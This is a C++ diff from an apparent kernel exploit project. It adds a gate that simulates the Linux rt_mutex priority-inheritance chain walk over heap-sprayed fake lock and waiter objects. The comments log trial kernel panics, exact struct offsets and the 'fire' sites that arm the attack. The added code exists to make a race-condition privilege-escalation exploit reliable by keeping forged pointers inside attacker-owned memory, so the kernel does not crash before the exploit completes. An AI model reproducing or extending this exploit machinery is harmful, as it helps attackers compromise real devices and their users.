@@ -24,6 +24,7 @@
 #define GHOSTLOCK_RACE_WALK_REPLAY_HPP
 
 #include <cstdint>
+#include <cstdio>
 #include <cstring>
 
 #include "memory/payload_builder.h"
@@ -527,6 +528,264 @@ namespace ghostlock::walkreplay {
         if (plus38_target < owned_lo || plus38_target >= owned_hi)
             return {false, "plus38-outside-owned"};
         return {true, nullptr};
+    }
+
+    /* ---- pass9 (DIAGNOSIS21): the full-chain containment gate -------------
+     * Trial 75: BOTH eager DIAGNOSIS20 single-hop +0x38 stamps returned
+     * verdict=ok, yet the sched_setattr-driven rt_mutex_adjust_prio_chain
+     * still panicked at the trial-74 death point (pc rt_mutex_adjust_prio_chain
+     * +0x3f0, fault LDR x9,[x8,#0x38] with x8=0x5dd7376720 - a
+     * slab-freelist-class garbage VA used as an OBJECT BASE). Root cause: the
+     * kernel walk follows MULTIPLE hops (lock -> owner task -> the task's PI
+     * wait list -> each waiter -> waiter->lock -> ...), and pass 8 gated only
+     * hop 1 (the arm node's own +0x38). A garbage word at depth N replays
+     * SAFE through the single-hop contract while the kernel dereferences it
+     * at depth N. This layer walks the WHOLE chain the kernel will traverse
+     * over the planted structure, with the SAME field offsets the kernel uses
+     * (the constants above).
+     *
+     * Hop vocabulary (field token -> kernel word):
+     *   owner    lock->owner              +0x18   (rtmutex.c:600 compare,
+     *          :697 clean-exit test)      the owner TASK pointer
+     *   pi_lock  task->pi_blocked_on      +0xA18  head of the task's PI wait
+     *          list - task_blocked_on_lock (rtmutex.c:757); the chain's next
+     *          WAITER rides this word
+     *   next     waiter->tree_entry.rb_right +0x08 ([684] enqueue descent,
+     *          right branch; also the [663] erase relink sibling)
+     *   prev     waiter->tree_entry.rb_left  +0x10 ([684] enqueue descent,
+     *          left branch)
+     *   plus38   waiter->lock             +0x38   (rtmutex.c:537 compare /
+     *          :579 follow + the top_waiter BUG_ON load,
+     *          v510236_rtmutex_common.h:60) - the pass8 contract, enforced at
+     *          EVERY depth now
+     *   cycle    a revisit of an already-visited object (see self-edge below)
+     *   bound    the hard cap on visited objects / iterations reached
+     *          (defensive fail-closed)
+     *   entry    the walk handoff identity itself is not a planted VA
+     *   chunk    the page buffer is absent (existing WALKGATE convention)
+     *
+     * Containment rule: every pointer VALUE along the chain must be nonzero
+     * and land in [owned_lo, owned_hi) - the sprayed chunk image the plant
+     * occupies - or in the optional image-task whitelist [wl_lo, wl_hi). Zero
+     * is a CLEAN TERMINUS exactly where the kernel stops there:
+     *   owner == 0           -> rtmutex.c:697 return 0 (production geometry:
+     *                          every planted header stamps owner=0, util.cpp
+     *                          legacy_header / payload_builder header build)
+     *   pi_blocked_on == 0   -> [13] no next_lock -> out_put_task exit
+     *   next/prev == 0       -> legitimate rb-tree LEAVES
+     * plus38 == 0 FAILS CLOSED (every planted node stamps its lock VA; a zero
+     * there is recycled/unplanted - the pass8 contract kept at every depth).
+     * A whitelisted-image owner is an ACCEPTED TERMINUS: the kernel acquires
+     * owner->pi_lock and exits at [10]-[13] with a known-empty pi_wait list -
+     * nothing further is dereferenced from the planted side, and (no
+     * kernel-read primitive, see below) nothing further CAN be verified.
+     * __rb_parent_color is EXCLUDED from containment: it carries RB color
+     * bits (the verified root encoding is the constant 1), not a raw pointer -
+     * a containment test would reject the constant.
+     * waiter->task (+0x30) is likewise NOT gated: its value is the live victim
+     * task VA (slide_init_task, util.cpp:436) by design, it is consumed only
+     * by the rtmutex.c:703-704 wake closure - governed additively by the
+     * pass7.2 predeposit_prio_veto rule - and gating it would veto EVERY arm
+     * (the trial 70/71 stall lesson).
+     *
+     * Bounds and cycles: at most kFullChainMaxNodes (16) distinct objects may
+     * be visited and at most that many loop iterations run. A SELF-EDGE - a
+     * link whose target lands inside the span of the object it was read from
+     * ([obj, obj+0x60)) - registers NO new visit and is tolerated; it mirrors
+     * the planter's own RB_CLEAR_NODE self-parent stamp (payload_builder.cpp:
+     * node+0x18 == node+0x18, the RT_EMPTY_NODE early-return contract). Any
+     * OTHER revisit is a CYCLE -> verdict bad, stamped with the link=cycle
+     * token. A pure self-loop therefore cannot hang the gate: it burns
+     * iterations until the bound fires (fail closed).
+     *
+     * Epistemology (unchanged from pass8 / pregate.hpp dormancy): no
+     * kernel-content read primitive exists, so "readable" means "resolves
+     * inside the owned extent at gate time over the page image the plant
+     * occupies" - the bookkeeping/stamp contract, enforced at fire time over
+     * freshly re-read words. The READER callback locates words by (object VA,
+     * field offset); it MUST return false for any VA it cannot represent
+     * (outside its window), and the walker fails closed there.
+     *
+     * Allocation-free and syscall-free on the verdict path (fixed-size visited
+     * array, const char* tokens, no heap): the SAME code runs inside the
+     * consumer's zero-syscall critical section as the on-device fire gate. */
+    inline constexpr std::size_t kFullChainMaxNodes = 16;
+
+    struct ChainFinding {
+        const char *field = nullptr; /* vocabulary above */
+        std::size_t link = 0;        /* 1-based hop index of the failed inspection */
+        std::uint64_t value = 0;     /* the pointer value that failed containment */
+        bool cycle = false;          /* the stamp prints link=cycle, not the number */
+    };
+
+    struct FullChainVerdict {
+        bool ok = false;
+        std::size_t hops = 0; /* pointer-word inspections performed (incl. the failing one) */
+        std::uint64_t owned_lo = 0, owned_hi = 0; /* echoed into the stamp */
+        ChainFinding fail{}; /* meaningful only when !ok */
+    };
+
+    [[nodiscard]] inline bool chain_contained(std::uint64_t v,
+            std::uint64_t lo, std::uint64_t hi) noexcept {
+        return v != 0 && v >= lo && v < hi;
+    }
+
+    /* Simulates rt_mutex_adjust_prio_chain over the planted structure:
+     * lock -> owner(+0x18) -> task's PI wait-list head(+0xA18) -> waiter
+     * words (+0x38/+0x08/+0x10) -> recurse on the reached lock, until a clean
+     * terminus (owner==0 / pi_blocked_on==0 / whitelisted image owner).
+     * `rd(obj_va, off, out)` returns false when the word is not representable
+     * (fail closed). Bounded, cycle-checked, allocation-free. */
+    template <class Reader>
+    [[nodiscard]] inline FullChainVerdict full_chain_gate(
+            std::uint64_t entry_lock, Reader &rd,
+            std::uint64_t owned_lo, std::uint64_t owned_hi,
+            std::uint64_t wl_lo = 0, std::uint64_t wl_hi = 0) noexcept {
+        FullChainVerdict rv{};
+        rv.owned_lo = owned_lo;
+        rv.owned_hi = owned_hi;
+        const bool wl_active = wl_lo != 0 && wl_hi > wl_lo;
+        std::uint64_t visited[kFullChainMaxNodes] = {};
+        std::size_t nvisited = 0;
+        std::size_t hops = 0;
+        std::size_t iter = 0;
+
+        const auto bad = [&](const char *field, std::uint64_t value,
+                             bool cycle) {
+            rv.ok = false;
+            rv.hops = hops;
+            rv.fail.field = field;
+            rv.fail.link = hops;
+            rv.fail.value = value;
+            rv.fail.cycle = cycle;
+            return rv;
+        };
+        const auto seen = [&](std::uint64_t va) {
+            for (std::size_t i = 0; i < nvisited; i++)
+                if (visited[i] == va) return true;
+            return false;
+        };
+        /* Self-edge tolerance: a link target landing inside the span of the
+         * object it was read from registers no new visit (the planter's
+         * RB_CLEAR_NODE self-parent pattern). The iteration bound caps any
+         * resulting pure self-loop. */
+        const auto self_edge = [](std::uint64_t obj, std::uint64_t target) {
+            return target >= obj && target < obj + 0x60;
+        };
+
+        if (!chain_contained(entry_lock, owned_lo, owned_hi))
+            return bad("entry", entry_lock, false);
+        visited[nvisited++] = entry_lock;
+
+        std::uint64_t lock = entry_lock;
+        for (;;) {
+            if (++iter > kFullChainMaxNodes)
+                return bad("bound", lock, false);
+
+            /* [A] owner hop: lock->owner (+0x18). */
+            hops++;
+            std::uint64_t owner = 0;
+            if (!rd(lock, kLockOwner, owner))
+                return bad("owner", lock + kLockOwner, false); /* window-unrepresentable */
+            if (owner == 0) { /* rtmutex.c:697 clean exit */
+                rv.ok = true;
+                rv.hops = hops;
+                return rv;
+            }
+            if (!chain_contained(owner, owned_lo, owned_hi)) {
+                if (wl_active && owner >= wl_lo && owner < wl_hi) {
+                    rv.ok = true; /* whitelisted image-task terminus */
+                    rv.hops = hops;
+                    return rv;
+                }
+                return bad("owner", owner, false);
+            }
+            if (nvisited >= kFullChainMaxNodes)
+                return bad("bound", owner, false);
+            if (seen(owner))
+                return bad("owner", owner, true); /* cycle */
+            visited[nvisited++] = owner;
+
+            /* [B] PI wait-list head hop: owner->pi_blocked_on (+0xA18). */
+            hops++;
+            std::uint64_t blocked = 0;
+            if (!rd(owner, kTPiBlockedOn, blocked))
+                return bad("pi_lock", owner + kTPiBlockedOn, false);
+            if (blocked == 0) { /* [13] no next_lock -> out_put_task exit */
+                rv.ok = true;
+                rv.hops = hops;
+                return rv;
+            }
+            if (!chain_contained(blocked, owned_lo, owned_hi))
+                return bad("pi_lock", blocked, false);
+            if (nvisited >= kFullChainMaxNodes)
+                return bad("bound", blocked, false);
+            if (seen(blocked))
+                return bad("pi_lock", blocked, true); /* cycle */
+            visited[nvisited++] = blocked;
+
+            /* [C] the waiter words: +0x38 lock, +0x08 right, +0x10 left. */
+            hops++;
+            std::uint64_t l38 = 0;
+            if (!rd(blocked, kWLock, l38))
+                return bad("plus38", blocked + kWLock, false);
+            if (l38 == 0 || !chain_contained(l38, owned_lo, owned_hi))
+                return bad("plus38", l38, false); /* pass8 strictness, every depth */
+            hops++;
+            std::uint64_t nxt = 0;
+            if (!rd(blocked, kWRight, nxt))
+                return bad("next", blocked + kWRight, false);
+            if (nxt != 0 && !self_edge(blocked, nxt) &&
+                !chain_contained(nxt, owned_lo, owned_hi))
+                return bad("next", nxt, false);
+            hops++;
+            std::uint64_t prv = 0;
+            if (!rd(blocked, kWLeft, prv))
+                return bad("prev", blocked + kWLeft, false);
+            if (prv != 0 && !self_edge(blocked, prv) &&
+                !chain_contained(prv, owned_lo, owned_hi))
+                return bad("prev", prv, false);
+
+            /* [D] recurse: the lock reached via +0x38 is the next chain node. */
+            if (self_edge(blocked, l38)) continue; /* tolerated self-edge */
+            lock = l38;
+            if (nvisited >= kFullChainMaxNodes)
+                return bad("bound", lock, false);
+            if (seen(lock))
+                return bad("plus38", lock, true); /* cycle at the lock re-entry */
+            visited[nvisited++] = lock;
+        }
+    }
+
+    /* The DIAGNOSIS21 stamp line (allocation-free snprintf; the SAME formatter
+     * feeds both fire sites and the host vectors):
+     *   ok:  DIAGNOSIS21 entry=<name> hops=<n> verdict=ok
+     *   bad: DIAGNOSIS21 entry=<name> hops=<n> verdict=bad link=<n>|cycle
+     *        field=<token> value=<ptr> expected=[<lo>,<hi>)
+     * Cycle findings print the link=cycle token in place of the hop number. */
+    inline std::size_t full_chain_stamp_line(char *buf, std::size_t cap,
+            const char *entry_name, const FullChainVerdict &v,
+            std::uint64_t owned_lo, std::uint64_t owned_hi) noexcept {
+        int n;
+        if (v.ok) {
+            n = snprintf(buf, cap, "DIAGNOSIS21 entry=%s hops=%zu verdict=ok",
+                         entry_name, v.hops);
+        } else {
+            char linktok[24];
+            if (v.fail.cycle)
+                std::snprintf(linktok, sizeof(linktok), "cycle");
+            else
+                std::snprintf(linktok, sizeof(linktok), "%zu", v.fail.link);
+            n = snprintf(buf, cap,
+                         "DIAGNOSIS21 entry=%s hops=%zu verdict=bad link=%s "
+                         "field=%s value=%016llx expected=[%016llx,%016llx)",
+                         entry_name, v.hops, linktok,
+                         v.fail.field ? v.fail.field : "?",
+                         (unsigned long long) v.fail.value,
+                         (unsigned long long) owned_lo,
+                         (unsigned long long) owned_hi);
+        }
+        return n > 0 ? static_cast<std::size_t>(n) : 0;
     }
 
     /* ---- Part 3: on-device pre-fire gate ---------------------------------
